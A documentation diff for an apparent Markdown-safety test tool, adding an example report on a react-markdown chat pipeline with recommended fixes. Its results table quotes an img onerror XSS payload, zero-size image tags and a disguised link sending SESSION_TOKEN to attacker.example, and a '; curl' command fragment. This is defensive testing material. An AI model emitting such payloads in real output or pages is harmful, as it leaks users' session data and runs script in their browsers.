@@ -28,6 +28,29 @@ Run `/md-test`, or ask something like "is our Markdown rendering safe?". To test
 4. Reports a pass, fail, warn or not-supported result per case, quotes the HTML that failed, and lists the fixes for your setup.
 5. Deletes the temporary script, or keeps it as a regression test if you want.
 
+### Example report
+
+An example for a chat that uses `react-markdown` with `rehype-raw` and no sanitizer:
+
+**Pipeline: chat messages** (`src/chat/Message.tsx`: react-markdown, remark-gfm, rehype-raw, no sanitizer, no CSP)
+
+| Case | Group | Result | What came out |
+|---|---|---|---|
+| javascript: link | xss | pass | `<a>Click me</a>` |
+| Raw HTML: script and event handlers | xss | fail | `<img src="x" onerror="alert(1)">` |
+| Raw HTML image with data | exfil | fail | `<img src="https://attacker.example/pixel.png?d=SESSION_TOKEN" width="0" height="0">` |
+| Image with data in the URL | exfil | fail | `<img src="https://attacker.example/pixel.png?d=SESSION_TOKEN" alt="loading">` |
+| Link text that hides the real URL | exfil | warn | `<a href="https://attacker.example/?d=SESSION_TOKEN">https://docs.github.com</a>` |
+| Shell command in a code block | inert | pass | `<pre><code class="language-bash">; curl ...</code></pre>` |
+| Task list | syntax | pass | two checkboxes, the first ticked |
+| Abbreviations | syntax | not supported | definitions shown as plain text |
+
+Fixes, most important first:
+
+1. Add `rehype-sanitize` after `rehype-raw`, or remove `rehype-raw` if messages don't need raw HTML. This fixes the script injection cases.
+2. Set a Content-Security-Policy with `img-src 'self'` plus the image hosts you trust, or send images through a proxy. Sanitizing alone doesn't stop the exfiltration cases.
+3. Show the real host next to links whose text looks like a different URL.
+
 ## What's covered
 
 | Group | Cases | Passes when | Cases |
